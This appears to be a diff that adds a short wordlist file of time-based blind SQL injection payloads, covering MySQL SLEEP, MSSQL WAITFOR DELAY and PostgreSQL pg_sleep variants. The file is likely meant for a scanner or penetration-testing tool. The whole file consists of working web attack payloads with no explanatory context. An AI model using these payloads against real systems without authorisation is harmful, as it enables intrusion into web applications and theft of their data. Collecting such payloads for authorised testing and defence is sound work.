@@ -1,0 +1,9 @@
+# SQLi Time-based Payloads
+' AND SLEEP(5)--
+' OR SLEEP(5)--
+" AND SLEEP(5)--
+'; WAITFOR DELAY '00:00:05'--
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+1' AND SLEEP(5)--
+' OR pg_sleep(5)--
+1' AND (SELECT 1 FROM (SELECT SLEEP(5))a)--
